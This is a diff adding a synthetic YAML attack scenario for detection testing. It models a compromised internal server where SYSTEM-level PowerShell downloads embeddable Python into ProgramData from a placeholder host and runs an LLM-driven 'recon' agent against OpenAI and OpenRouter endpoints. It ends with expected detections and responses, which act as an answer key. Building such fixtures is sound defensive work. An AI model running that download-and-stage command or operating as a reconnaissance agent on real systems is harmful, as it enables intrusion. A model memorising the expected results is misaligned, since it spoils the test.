@@ -1,0 +1,39 @@
+# Synthetic scenario: an internal application server (class D) starts talking to LLM APIs / a reseller - an operator's
+# foothold running an agent locally (embeddable Python dropped under ProgramData), the pattern behind ARTEX hunt H5.
+id: atk11_server_llm_api
+kind: attack
+title: Internal server talks to LLM APIs and a reseller - embeddable Python agent under ProgramData
+provenance:
+  - 'prior research: artex_hunts.kql H5 (servers talking to LLM APIs / resellers)'
+  - 'observed intrusion pattern (generalised, synthetic)'
+seed: 1111
+domain: corp.example.org
+assets:
+  - {host: app01, ip: 192.0.2.30, class: D, role: server, os: WindowsServer2019}
+actors:
+  llm: 198.51.100.160
+  reseller: 198.51.100.161
+  dl: 198.51.100.162
+events:
+  - {t: 0, type: process_create, image: powershell.exe, parent_image: 'C:\Windows\System32\cmd.exe', user: 'NT AUTHORITY\SYSTEM', cmdline: 'powershell.exe -nop -c "iwr https://downloads.example.net/python-3.12.7-embed-amd64.zip -OutFile C:\ProgramData\py\py.zip; Expand-Archive C:\ProgramData\py\py.zip C:\ProgramData\py -Force"'}
+  - {dt: 0.3, type: dns, image: powershell.exe, query: downloads.example.net, answer: 198.51.100.162}
+  - {dt: 0.1, type: network_conn, image: powershell.exe, dst: dl, dst_port: 443, remote_host: downloads.example.net, bytes_in: 11010048}
+  - {dt: 3, type: file_create, image: powershell.exe, path: 'C:\ProgramData\py\py.zip', size: 11010048}
+  - {dt: 2, type: file_create, image: powershell.exe, path: 'C:\ProgramData\py\python.exe', size: 103192}
+  - {dt: 5, type: process_create, image: 'C:\ProgramData\py\python.exe', parent_image: powershell.exe, cmdline: 'C:\ProgramData\py\python.exe C:\ProgramData\py\agent.py --model gpt-4o --task recon'}
+  - {dt: 0.5, type: dns, image: python.exe, query: api.openai.com, answer: 198.51.100.160}
+  - {dt: 0.2, type: network_conn, image: python.exe, dst: llm, dst_port: 443, remote_host: api.openai.com, app: openai-api, bytes_out: 6200, bytes_in: 2900, repeat: 15, every: 5, jitter: 2}
+  - {t: 120, type: dns, image: python.exe, query: openrouter.ai, answer: 198.51.100.161}
+  - {dt: 0.2, type: network_conn, image: python.exe, dst: reseller, dst_port: 443, remote_host: openrouter.ai, app: openrouter, bytes_out: 7100, bytes_in: 3300, repeat: 10, every: 6, jitter: 2}
+expected:
+  aia:
+    - {id: AIA-12, confidence: Medium, via: [fw, edr]}
+  score_band: noise
+  top_confidence: Medium
+  target_class: D
+  response:
+    A: 'auto-block IP, page; T0 prevention only'
+    B: 'auto-block IP, notify; T0 prevention only'
+    C: 'auto-block IP, notify; T0 prevention only'
+    D: 'block IP, notify; T0 prevention only'
+    E: 'notify; T0 prevention only'
